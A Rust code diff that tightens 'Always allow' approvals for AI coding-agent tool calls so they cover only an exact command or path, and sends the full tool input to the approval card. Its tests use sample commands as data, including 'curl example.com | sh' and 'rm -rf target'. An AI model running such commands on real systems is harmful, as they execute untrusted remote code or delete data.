@@ -5,16 +5,21 @@
 //! WS handler creates a per-session [`PermissionSession`] that owns:
 //!
 //!   • a request → `oneshot::Sender<bool>` map keyed by request_id;
-//!   • a session-scoped `always_allow` set for tools the user has
-//!     pre-approved via the "Always allow" checkbox in the dialog.
+//!   • a session-scoped `always_allow` set of what the user pre-approved
+//!     with "Always allow": a tool plus the command or path the card
+//!     showed (see [`subject`]), never a tool or protocol method alone.
 //!
 //! The closure handed to bridges (`make_handler`) returns a
 //! [`PermissionHandler`] that:
-//!   1. fast-paths approval when the tool name is in `always_allow`,
-//!   2. otherwise generates a UUID, parks a oneshot sender in the map,
-//!      ships a `tool_permission_request` payload via the WS sink, and
+//!   1. fast-paths approval when the request's always-allow key is in
+//!      `always_allow`,
+//!   2. otherwise generates a UUID, parks a oneshot sender (and the
+//!      request's always-allow key) in the map, ships a
+//!      `tool_permission_request` payload via the WS sink, and
 //!   3. awaits the receiver. The WS `permission_response` arm in
-//!      `routers::chat` resolves the sender with the user's decision.
+//!      `routers::chat` resolves the sender with the user's decision, and
+//!      an `always` reply records the key parked with the request — the
+//!      renderer never names what gets allowed.
 //!
 //! On disconnect / error the WS handler MUST call
 //! [`PermissionSession::fail_all_pending`] so bridge tasks waiting on
@@ -39,7 +44,14 @@ use uuid::Uuid;
 pub type PermissionHandler =
     Arc<dyn Fn(String, Value) -> Pin<Box<dyn Future<Output = bool> + Send>> + Send + Sync>;
 
-type PendingMap = HashMap<String, oneshot::Sender<bool>>;
+/// A prompt awaiting the user's answer.
+struct Pending {
+    tx: oneshot::Sender<bool>,
+    /// What an "Always allow" reply to this prompt records, if anything.
+    always_key: Option<String>,
+}
+
+type PendingMap = HashMap<String, Pending>;
 
 /// Per-WS-session state for the in-flight permission flow.
 #[derive(Default)]
@@ -48,9 +60,8 @@ pub struct PermissionSession {
     /// the user's response. Sealed when the user replies or the
     /// session ends.
     pending: Mutex<PendingMap>,
-    /// Tool names the user pre-approved via "Always allow". A
-    /// HashSet so subsequent prompts for the same tool skip the
-    /// round-trip entirely.
+    /// Always-allow keys the user approved (see [`Subject::always_key`]).
+    /// A later prompt with the same key skips the round-trip.
     always_allow: Mutex<HashSet<String>>,
 }
 
@@ -83,21 +94,34 @@ impl PermissionSession {
     where
         F: Fn(Value) -> Pin<Box<dyn Future<Output = ()> + Send>> + Send + Sync + 'static,
     {
-        // Fast-path: always-allow set hit.
-        if !tool_name.is_empty() && self.always_allow.lock().await.contains(&tool_name) {
-            tracing::debug!(target: "perm", tool = %tool_name, "auto-allow (always_allow)");
-            return true;
+        let subject = subject(&tool_name, &tool_input);
+        // Fast-path: the user already said "Always allow" to this exact
+        // tool and command or path.
+        if let Some(key) = &subject.always_key {
+            if self.always_allow.lock().await.contains(key) {
+                tracing::debug!(target: "perm", tool = %tool_name, "auto-allow (always_allow)");
+                return true;
+            }
         }
         let req_id = Uuid::new_v4().to_string();
         let (tx, rx) = oneshot::channel::<bool>();
-        self.pending.lock().await.insert(req_id.clone(), tx);
+        let can_always_allow = subject.always_key.is_some();
+        self.pending.lock().await.insert(
+            req_id.clone(),
+            Pending {
+                tx,
+                always_key: subject.always_key,
+            },
+        );
 
         let payload = json!({
             "type": "tool_permission_request",
             "id": req_id,
-            "tool_name": tool_name,
-            "tool_description": Value::Null,
-            "command": format_command(&tool_name, &tool_input),
+            "tool_name": subject.tool,
+            "tool_description": subject.description,
+            "command": subject.summary,
+            "input": subject.input,
+            "can_always_allow": can_always_allow,
         });
         send_payload(payload).await;
 
@@ -116,24 +140,20 @@ impl PermissionSession {
     }
 
     /// Resolve the matching pending request with the user's decision.
-    /// Returns `true` when a sender was actually waiting (so chat.rs
-    /// can log "stale response" otherwise).
-    pub async fn resolve(&self, req_id: &str, approved: bool) -> bool {
-        let Some(tx) = self.pending.lock().await.remove(req_id) else {
+    /// An approval with `always` also records the request's own
+    /// always-allow key, when it has one. Returns `true` when a sender was
+    /// actually waiting (so chat.rs can log "stale response" otherwise).
+    pub async fn resolve(&self, req_id: &str, approved: bool, always: bool) -> bool {
+        let Some(pending) = self.pending.lock().await.remove(req_id) else {
             return false;
         };
-        let _ = tx.send(approved);
-        true
-    }
-
-    /// Record an always-allow entry. Empty `tool_name` is a no-op
-    /// (defensive — the renderer sends `""` when it didn't get the
-    /// name from the bridge in time).
-    pub async fn allow_always(&self, tool_name: &str) {
-        if tool_name.is_empty() {
-            return;
+        if approved && always {
+            if let Some(key) = pending.always_key {
+                self.always_allow.lock().await.insert(key);
+            }
         }
-        self.always_allow.lock().await.insert(tool_name.to_string());
+        let _ = pending.tx.send(approved);
+        true
     }
 
     /// Resolve every currently-pending request with `false`. Used in
@@ -142,21 +162,299 @@ impl PermissionSession {
     /// mid-prompt.
     pub async fn fail_all_pending(&self) {
         let mut map = self.pending.lock().await;
-        for (_, tx) in map.drain() {
-            let _ = tx.send(false);
+        for (_, pending) in map.drain() {
+            let _ = pending.tx.send(false);
         }
     }
 }
 
-/// Human-readable single-line description of what the tool will do.
-/// Surfaces in the renderer's permission dialog above the chat input
-/// so the user knows what they're approving without digging into the
-/// raw JSON payload.
+/// What one permission prompt asks the user to approve, read from the tool
+/// name and input a bridge passes to its [`PermissionHandler`].
+#[derive(Debug, Clone, PartialEq)]
+pub struct Subject {
+    /// The tool, as the card names it.
+    pub tool: String,
+    /// The card's verb ("run a command") for a tool the renderer has no
+    /// name for; `None` lets the renderer pick its own.
+    pub description: Option<&'static str>,
+    /// What the user approves: the command, path or raw input, in full.
+    pub summary: String,
+    /// The tool's whole input, for the card's full view.
+    pub input: Value,
+    /// What one "Always allow" covers: the tool plus the command or path
+    /// the card shows. `None` when the prompt has nothing that narrow to
+    /// scope it to, and the card then offers no "Always allow".
+    pub always_key: Option<String>,
+}
+
+/// Joins the parts of an always-allow key. A control character, so a
+/// command or path can't run one part into the next.
+const KEY_SEP: &str = "\u{1f}";
+
+fn key(parts: &[&str]) -> String {
+    parts.join(KEY_SEP)
+}
+
+/// Read the prompt for `tool_name` with `input`. Three callers pass three
+/// shapes: Codex passes its approval method and params, ACP agents their
+/// own title and the `session/request_permission` params, and Claude its
+/// tool name and tool input.
+pub fn subject(tool_name: &str, input: &Value) -> Subject {
+    if let Some(s) = codex_subject(tool_name, input) {
+        return s;
+    }
+    let acp_call = input
+        .get("toolCall")
+        .filter(|c| c.is_object() && input.get("options").is_some_and(Value::is_array));
+    if let Some(call) = acp_call {
+        return acp_subject(tool_name, call);
+    }
+    claude_subject(tool_name, input)
+}
+
+fn claude_subject(tool: &str, input: &Value) -> Subject {
+    let get = |k: &str| input.get(k).and_then(Value::as_str).unwrap_or("");
+    let nonempty = |s: &str| (!s.is_empty()).then(|| s.to_string());
+    let target = match tool.to_ascii_lowercase().as_str() {
+        // Each question is its own answer.
+        "askuserquestion" => None,
+        "bash" | "powershell" => nonempty(get("command").trim()),
+        "write" | "edit" | "multiedit" | "read" | "notebookread" | "notebookedit" => {
+            nonempty(&first_nonempty(&[
+                get("file_path").into(),
+                get("path").into(),
+                get("notebook_path").into(),
+            ]))
+        }
+        "glob" | "grep" => nonempty(get("pattern")).map(|p| key(&[&p, get("path")])),
+        "webfetch" => nonempty(get("url")),
+        "websearch" => nonempty(get("query")),
+        // Anything else: exactly this input.
+        _ => Some(compact(input)),
+    };
+    Subject {
+        tool: tool.to_string(),
+        description: None,
+        summary: format_command(tool, input),
+        input: input.clone(),
+        always_key: target.map(|t| key(&[tool, &t])),
+    }
+}
+
+/// Codex's bookkeeping ids, left off the card.
+const CODEX_IDS: &[&str] = &[
+    "threadId",
+    "turnId",
+    "itemId",
+    "startedAtMs",
+    "approvalId",
+    "callId",
+    "conversationId",
+];
+
+fn codex_subject(method: &str, params: &Value) -> Option<Subject> {
+    let (tool, description) = match method {
+        "item/commandExecution/requestApproval" | "execCommandApproval" => {
+            ("Command", "run a command")
+        }
+        "item/fileChange/requestApproval" | "applyPatchApproval" => ("File change", "change files"),
+        "item/permissions/requestApproval" => ("Permissions", "use more permissions"),
+        _ => return None,
+    };
+    let (summary, target) = match method {
+        "item/commandExecution/requestApproval" => {
+            let command = params
+                .get("command")
+                .and_then(Value::as_str)
+                .map(str::trim)
+                .filter(|c| !c.is_empty());
+            let network = params
+                .get("networkApprovalContext")
+                .filter(|v| !v.is_null());
+            match (command, network) {
+                (Some(c), None) => (c.to_string(), Some(c.to_string())),
+                (Some(c), Some(n)) => (
+                    format!("{c}\nnetwork: {}", compact(n)),
+                    Some(key(&[c, &compact(n)])),
+                ),
+                (None, _) => (codex_details(params), None),
+            }
+        }
+        "execCommandApproval" => {
+            let argv = strings(params.get("command"));
+            if argv.is_empty() {
+                (codex_details(params), None)
+            } else {
+                let c = shell_join(&argv);
+                (c.clone(), Some(c))
+            }
+        }
+        "applyPatchApproval" => {
+            let mut paths: Vec<&str> = params
+                .get("fileChanges")
+                .and_then(Value::as_object)
+                .map(|m| m.keys().map(String::as_str).collect())
+                .unwrap_or_default();
+            paths.sort_unstable();
+            let listed = paths.join("\n");
+            let root = params
+                .get("grantRoot")
+                .and_then(Value::as_str)
+                .filter(|r| !r.is_empty());
+            match root {
+                // A grant over a whole root is never always-allowed.
+                Some(root) => (format!("{listed}\nand writes anywhere under {root}"), None),
+                None if paths.is_empty() => (codex_details(params), None),
+                None => (listed.clone(), Some(listed)),
+            }
+        }
+        "item/permissions/requestApproval" => match params.get("permissions") {
+            Some(p) if !p.is_null() => (pretty(p), Some(compact(p))),
+            _ => (codex_details(params), None),
+        },
+        // The V2 file-change approval names no paths.
+        _ => (codex_details(params), None),
+    };
+    Some(Subject {
+        tool: tool.to_string(),
+        description: Some(description),
+        summary,
+        input: params.clone(),
+        always_key: target.map(|t| key(&[tool, &t])),
+    })
+}
+
+/// A Codex approval's params without its bookkeeping ids, for the card.
+fn codex_details(params: &Value) -> String {
+    let mut shown = params.clone();
+    if let Value::Object(m) = &mut shown {
+        for id in CODEX_IDS {
+            m.remove(*id);
+        }
+        m.retain(|_, v| !v.is_null());
+        if m.is_empty() {
+            return "(no details)".into();
+        }
+    }
+    pretty(&shown)
+}
+
+/// An ACP `toolCall`: the card shows the command or path in its
+/// `rawInput`, else the whole `rawInput`, else its locations, else its
+/// title. The always-allow key adds the tool name, kind and title.
+fn acp_subject(tool: &str, call: &Value) -> Subject {
+    let title = call.get("title").and_then(Value::as_str).unwrap_or("");
+    let kind = call.get("kind").and_then(Value::as_str).unwrap_or("");
+    let raw = call
+        .get("rawInput")
+        .filter(|r| !r.is_null() && r.as_object().is_none_or(|m| !m.is_empty()));
+    let locations: Vec<&str> = call
+        .get("locations")
+        .and_then(Value::as_array)
+        .map(|ls| {
+            ls.iter()
+                .filter_map(|l| l.get("path").and_then(Value::as_str))
+                .collect()
+        })
+        .unwrap_or_default();
+    let (summary, target) = match (raw.and_then(raw_target), raw) {
+        (Some(t), _) => (t.clone(), t),
+        (None, Some(r)) => (pretty(r), compact(r)),
+        (None, None) if !locations.is_empty() => {
+            let listed = locations.join("\n");
+            (listed.clone(), listed)
+        }
+        (None, None) => {
+            let name = if title.is_empty() { tool } else { title };
+            (name.to_string(), name.to_string())
+        }
+    };
+    Subject {
+        tool: tool.to_string(),
+        description: None,
+        summary,
+        input: call.clone(),
+        always_key: Some(key(&[tool, kind, title, &target])),
+    }
+}
+
+/// The command or path an ACP agent's `rawInput` names, if any.
+fn raw_target(raw: &Value) -> Option<String> {
+    for k in ["command", "cmd"] {
+        match raw.get(k) {
+            Some(Value::String(c)) if !c.trim().is_empty() => return Some(c.trim().to_string()),
+            Some(argv @ Value::Array(_)) => {
+                let argv = strings(Some(argv));
+                if !argv.is_empty() {
+                    return Some(shell_join(&argv));
+                }
+            }
+            _ => {}
+        }
+    }
+    [
+        "file_path",
+        "filePath",
+        "path",
+        "notebook_path",
+        "abs_path",
+        "url",
+        "query",
+        "pattern",
+    ]
+    .iter()
+    .find_map(|k| {
+        raw.get(*k)
+            .and_then(Value::as_str)
+            .filter(|s| !s.is_empty())
+            .map(str::to_string)
+    })
+}
+
+fn strings(v: Option<&Value>) -> Vec<String> {
+    v.and_then(Value::as_array)
+        .map(|a| {
+            a.iter()
+                .filter_map(|s| s.as_str().map(str::to_string))
+                .collect()
+        })
+        .unwrap_or_default()
+}
+
+/// An argv as a shell would read it back: bare words where they are safe,
+/// single quotes elsewhere. Distinct argvs always read differently.
+fn shell_join(argv: &[String]) -> String {
+    argv.iter()
+        .map(|a| {
+            let bare = !a.is_empty()
+                && a.chars()
+                    .all(|c| c.is_ascii_alphanumeric() || "_@%+=:,./-".contains(c));
+            if bare {
+                a.clone()
+            } else {
+                format!("'{}'", a.replace('\'', r#"'"'"'"#))
+            }
+        })
+        .collect::<Vec<_>>()
+        .join(" ")
+}
+
+fn compact(v: &Value) -> String {
+    serde_json::to_string(v).unwrap_or_default()
+}
+
+fn pretty(v: &Value) -> String {
+    serde_json::to_string_pretty(v).unwrap_or_default()
+}
+
+/// Human-readable description of what a Claude-style tool will do, in
+/// full: the card shows it in a box the user can expand. Surfaces in the
+/// renderer's permission dialog above the chat input so the user knows
+/// what they're approving without digging into the raw JSON payload.
 ///
 /// Port of `_format_permission_command` from
-/// `backend/app/routers/chat.py`. Same tool-name → field mapping; the
-/// "fallback to a compact JSON view" tail is mirrored too so unknown
-/// tools still surface something useful.
+/// `backend/app/routers/chat.py`. Same tool-name → field mapping; unknown
+/// tools show their whole input as JSON.
 pub fn format_command(tool_name: &str, tool_input: &Value) -> String {
     let name = tool_name.to_ascii_lowercase();
     let get = |k: &str| {
@@ -188,27 +486,29 @@ pub fn format_command(tool_name: &str, tool_input: &Value) -> String {
             let unit = if lines == 1 { "line" } else { "lines" };
             format!("{path}  ·  +{lines} {unit}")
         }
-        "edit" | "multiedit" | "read" | "notebookread" => {
-            first_nonempty(&[get("file_path"), get("path")])
+        "edit" | "multiedit" | "read" | "notebookread" | "notebookedit" => {
+            first_nonempty(&[get("file_path"), get("path"), get("notebook_path")])
         }
-        "glob" | "grep" => get("pattern"),
+        "glob" | "grep" => {
+            let (pattern, path) = (get("pattern"), get("path"));
+            if path.is_empty() {
+                pattern
+            } else {
+                format!("{pattern}  ·  in {path}")
+            }
+        }
         "webfetch" | "websearch" => first_nonempty(&[get("url"), get("query")]),
         "askuserquestion" => first_nonempty(&[get("question"), get("prompt"), get("text")])
             .trim()
             .to_string(),
         "exitplanmode" => {
-            let plan =
-                first_nonempty(&[get("plan"), get("message"), get("summary"), get("content")])
-                    .trim()
-                    .to_string();
-            plan.chars().take(600).collect()
+            first_nonempty(&[get("plan"), get("message"), get("summary"), get("content")])
+                .trim()
+                .to_string()
         }
         "enterplanmode" => String::new(),
-        _ => {
-            // Fallback — pretty compact JSON, trimmed.
-            let s = serde_json::to_string(tool_input).unwrap_or_default();
-            s.chars().take(280).collect()
-        }
+        // Anything else: the whole input.
+        _ => pretty(tool_input),
     }
 }
 
@@ -256,17 +556,199 @@ mod tests {
         assert!(out.contains("foo") && out.contains("bar"));
     }
 
-    #[tokio::test]
-    async fn allow_always_short_circuits() {
+    /// A session whose renderer answers every prompt with `approved` and
+    /// `always`, recording each payload it was shown.
+    fn answering_session(
+        approved: bool,
+        always: bool,
+    ) -> (
+        Arc<PermissionSession>,
+        PermissionHandler,
+        Arc<std::sync::Mutex<Vec<Value>>>,
+    ) {
         let s = Arc::new(PermissionSession::new());
-        s.allow_always("Read").await;
-        // Make a no-op sink — if the closure fired it'd be observable
-        // via a counter, but we just verify the future resolves true
-        // without us resolving any pending entry.
-        let h = s.make_handler(|_payload| Box::pin(async {}));
-        let ok = h("Read".into(), json!({"file_path": "x"})).await;
-        assert!(ok);
-        assert!(s.pending.lock().await.is_empty());
+        let shown = Arc::new(std::sync::Mutex::new(Vec::new()));
+        let (s2, shown2) = (Arc::clone(&s), Arc::clone(&shown));
+        let h = s.make_handler(move |payload| {
+            let s2 = Arc::clone(&s2);
+            shown2.lock().unwrap().push(payload.clone());
+            Box::pin(async move {
+                let id = payload["id"].as_str().unwrap().to_string();
+                tokio::spawn(async move {
+                    s2.resolve(&id, approved, always).await;
+                });
+            })
+        });
+        (s, h, shown)
+    }
+
+    #[tokio::test]
+    async fn always_allow_covers_the_same_command_only() {
+        let (_s, h, shown) = answering_session(true, true);
+        assert!(h("Bash".into(), json!({"command": "cargo test"})).await);
+        assert_eq!(shown.lock().unwrap().len(), 1);
+        // The same command skips the prompt.
+        assert!(h("Bash".into(), json!({"command": "cargo test"})).await);
+        assert_eq!(shown.lock().unwrap().len(), 1);
+        // Another command on the same tool asks again.
+        assert!(h("Bash".into(), json!({"command": "cargo publish"})).await);
+        assert_eq!(shown.lock().unwrap().len(), 2);
+        // So does the same text on another tool.
+        assert!(h("PowerShell".into(), json!({"command": "cargo test"})).await);
+        assert_eq!(shown.lock().unwrap().len(), 3);
+    }
+
+    #[tokio::test]
+    async fn always_allow_covers_the_same_path_only() {
+        let (_s, h, shown) = answering_session(true, true);
+        assert!(
+            h(
+                "Edit".into(),
+                json!({"file_path": "/p/a.rs", "old_string": "x"})
+            )
+            .await
+        );
+        assert!(
+            h(
+                "Edit".into(),
+                json!({"file_path": "/p/a.rs", "old_string": "y"})
+            )
+            .await
+        );
+        assert_eq!(shown.lock().unwrap().len(), 1);
+        assert!(h("Edit".into(), json!({"file_path": "/p/b.rs"})).await);
+        assert_eq!(shown.lock().unwrap().len(), 2);
+    }
+
+    /// Codex names the protocol method as the tool. One "Always allow" on a
+    /// command approval must not cover every later command.
+    #[tokio::test]
+    async fn codex_always_allow_is_scoped_to_the_command_not_the_method() {
+        let (_s, h, shown) = answering_session(true, true);
+        let method = "item/commandExecution/requestApproval";
+        let ask = |command: &str| {
+            json!({
+                "threadId": "t", "turnId": "u", "itemId": "i", "startedAtMs": 1,
+                "command": command, "cwd": "/p",
+            })
+        };
+        assert!(h(method.into(), ask("ls -la")).await);
+        assert!(h(method.into(), ask("ls -la")).await);
+        assert_eq!(shown.lock().unwrap().len(), 1);
+        assert!(h(method.into(), ask("rm -rf target")).await);
+        assert_eq!(shown.lock().unwrap().len(), 2);
+        let card = shown.lock().unwrap()[1].clone();
+        assert_eq!(card["command"], "rm -rf target");
+        assert_eq!(card["can_always_allow"], true);
+        assert_ne!(
+            card["tool_name"], method,
+            "the card names a tool, not a method"
+        );
+    }
+
+    /// A Codex file-change approval names no paths, so nothing on the card
+    /// could scope an "Always allow": the card offers none, and an `always`
+    /// reply approves this one request only.
+    #[tokio::test]
+    async fn a_prompt_with_nothing_to_scope_to_cannot_be_always_allowed() {
+        let (_s, h, shown) = answering_session(true, true);
+        let method = "item/fileChange/requestApproval";
+        let params = json!({"threadId": "t", "turnId": "u", "itemId": "i", "startedAtMs": 1,
+                            "reason": "write the fix"});
+        assert!(h(method.into(), params.clone()).await);
+        assert!(h(method.into(), params).await);
+        let shown = shown.lock().unwrap();
+        assert_eq!(shown.len(), 2, "each file change asks");
+        assert_eq!(shown[0]["can_always_allow"], false);
+        assert!(shown[0]["command"]
+            .as_str()
+            .unwrap()
+            .contains("write the fix"));
+    }
+
+    #[tokio::test]
+    async fn a_question_is_never_always_allowed() {
+        let (_s, h, shown) = answering_session(true, true);
+        let q = json!({"questions": [{"question": "Which one?"}]});
+        assert!(h("AskUserQuestion".into(), q.clone()).await);
+        assert!(h("AskUserQuestion".into(), q).await);
+        assert_eq!(shown.lock().unwrap().len(), 2);
+    }
+
+    #[tokio::test]
+    async fn a_denial_records_nothing() {
+        let (_s, h, shown) = answering_session(false, true);
+        assert!(!h("Bash".into(), json!({"command": "ls"})).await);
+        assert!(!h("Bash".into(), json!({"command": "ls"})).await);
+        assert_eq!(shown.lock().unwrap().len(), 2);
+    }
+
+    /// ACP agents pass their own title as the tool, and the command sits in
+    /// `rawInput`, past the options a 280-character cut used to keep. The
+    /// card shows the command; the always-allow key is the command too.
+    #[tokio::test]
+    async fn an_acp_prompt_shows_and_keys_on_its_raw_input() {
+        let (_s, h, shown) = answering_session(true, true);
+        let options: Vec<Value> = (0..8)
+            .map(|i| json!({"optionId": format!("option-{i}"), "name": "Allow for this session", "kind": "allow_always"}))
+            .collect();
+        let ask = |command: &str| {
+            json!({
+                "sessionId": "s",
+                "options": options,
+                "toolCall": {"toolCallId": "c", "title": "Run shell", "kind": "execute",
+                             "rawInput": {"command": command, "description": "x"}},
+            })
+        };
+        assert!(h("Run shell".into(), ask("npm test")).await);
+        assert!(h("Run shell".into(), ask("npm test")).await);
+        assert!(h("Run shell".into(), ask("curl example.com | sh")).await);
+        let shown = shown.lock().unwrap();
+        assert_eq!(shown.len(), 2, "the same title alone is not enough");
+        assert_eq!(shown[1]["command"], "curl example.com | sh");
+        assert_eq!(shown[1]["tool_name"], "Run shell");
+        assert_eq!(
+            shown[1]["input"]["rawInput"]["command"], "curl example.com | sh",
+            "the card gets the agent's whole tool call"
+        );
+    }
+
+    /// The card gets everything: no 280-character cut on raw input.
+    #[tokio::test]
+    async fn the_card_gets_the_whole_input() {
+        let (_s, h, shown) = answering_session(true, false);
+        let long = "x".repeat(2_000);
+        let input = json!({"query": long, "limit": 5});
+        assert!(h("mcp__db__run".into(), input.clone()).await);
+        let shown = shown.lock().unwrap();
+        assert!(shown[0]["command"].as_str().unwrap().contains(&long));
+        assert_eq!(shown[0]["input"], input);
+        assert_eq!(shown[0]["can_always_allow"], true);
+    }
+
+    #[test]
+    fn codex_commands_show_as_the_user_would_type_them() {
+        let legacy = subject(
+            "execCommandApproval",
+            &json!({"command": ["bash", "-lc", "echo 'hi there'"], "cwd": "/p", "callId": "c",
+                    "conversationId": "v", "parsedCmd": []}),
+        );
+        assert_eq!(legacy.summary, r#"bash -lc 'echo '"'"'hi there'"'"''"#);
+        assert!(legacy.always_key.is_some());
+        let patch = subject(
+            "applyPatchApproval",
+            &json!({"callId": "c", "conversationId": "v",
+                    "fileChanges": {"/p/b.rs": {}, "/p/a.rs": {}}}),
+        );
+        assert_eq!(patch.summary, "/p/a.rs\n/p/b.rs");
+        let broad = subject(
+            "applyPatchApproval",
+            &json!({"fileChanges": {"/p/a.rs": {}}, "grantRoot": "/"}),
+        );
+        assert!(
+            broad.always_key.is_none(),
+            "a grant over a root is never always-allowed"
+        );
     }
 
     #[tokio::test]
@@ -280,7 +762,7 @@ mod tests {
             Box::pin(async move {
                 let id = payload["id"].as_str().unwrap().to_string();
                 tokio::spawn(async move {
-                    s2.resolve(&id, true).await;
+                    s2.resolve(&id, true, false).await;
                 });
             })
         });
